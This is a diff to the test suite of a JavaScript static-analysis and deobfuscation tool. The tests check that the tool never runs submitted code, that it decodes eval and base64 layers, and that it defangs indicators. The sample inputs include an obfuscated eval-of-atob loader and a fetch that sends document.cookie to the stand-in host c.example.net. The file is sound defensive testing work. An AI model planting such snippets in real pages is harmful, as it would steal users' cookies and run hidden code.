@@ -82,7 +82,11 @@ test('treats submitted JavaScript as data and never executes it', () => {
   const source = 'eval((process.stdout.write("JSDECODER_SOURCE_EXECUTED"), "1"));';
   const result = invoke(['analyze', '-', '--json'], source);
   assert.equal(result.status, 0, result.stderr);
-  assert.ok(!result.stdout.includes('JSDECODER_SOURCE_EXECUTED'));
+  // The report quotes the source as evidence, so the marker may appear inside the JSON; running the
+  // source would print it bare, ahead of the report.
+  assert.ok(result.stdout.startsWith('{'), result.stdout.slice(0, 80));
+  assert.equal(result.stdout.split('JSDECODER_SOURCE_EXECUTED').length - 1,
+    JSON.stringify(JSON.parse(result.stdout)).split('JSDECODER_SOURCE_EXECUTED').length - 1);
   assert.ok(!result.stderr.includes('JSDECODER_SOURCE_EXECUTED'));
   assert.ok(JSON.parse(result.stdout).findings.some((finding) => finding.id === 'dynamic-code-execution'));
 });
@@ -94,4 +98,30 @@ test('beautify and decode commands consume source and produce text output', asyn
   const decoded = invoke(['decode', '-'], "const payload = 'SGVsbG8gZnJvbSBzdGF0aWMgZGF0YQ==';");
   assert.equal(decoded.status, 0, decoded.stderr);
   assert.match(decoded.stdout, /Hello from static data/);
+});
+
+test('deobfuscate prints the readable source and every decoded layer', () => {
+  const result = invoke(['deobfuscate', '-'], 'var k = "ev" + "al"; window[k](atob("ZmV0Y2goJ2h0dHBzOi8vYy5leGFtcGxlLm5ldC94Jyk="));');
+  assert.equal(result.status, 0, result.stderr);
+  assert.match(result.stdout, /window\.eval\(/);
+  assert.match(result.stdout, /layer 1, via eval/);
+  assert.match(result.stdout, /fetch\('https:\/\/c\.example\.net\/x'\)/);
+});
+
+test('the readable report lists where each finding occurs and how far to trust it', () => {
+  const result = invoke(['analyze', '-'], 'eval(a);\neval(b);\nfetch("https://c.example.net/x", { body: document.cookie });');
+  assert.equal(result.status, 0, result.stderr);
+  assert.match(result.stdout, /Confidence: high/);
+  assert.match(result.stdout, /line 1: eval\(a\)/);
+  assert.match(result.stdout, /line 2: eval\(b\)/);
+  assert.match(result.stdout, /cookies → https:\/\/c\.example\.net\/x/);
+  assert.match(result.stdout, /https:\/\/c\.example\.net\/x/);
+});
+
+test('--defang makes indicators unclickable in both output formats', () => {
+  const source = 'fetch("https://c.example.net/x");';
+  assert.match(invoke(['analyze', '-', '--defang'], source).stdout, /hxxps:\/\/c\[\.\]example\[\.\]net\/x/);
+  const report = JSON.parse(invoke(['analyze', '-', '--json', '--defang'], source).stdout);
+  assert.deepEqual(report.indicators.urls, ['hxxps://c[.]example[.]net/x']);
+  assert.deepEqual(report.indicators.domains, ['c[.]example[.]net']);
 });
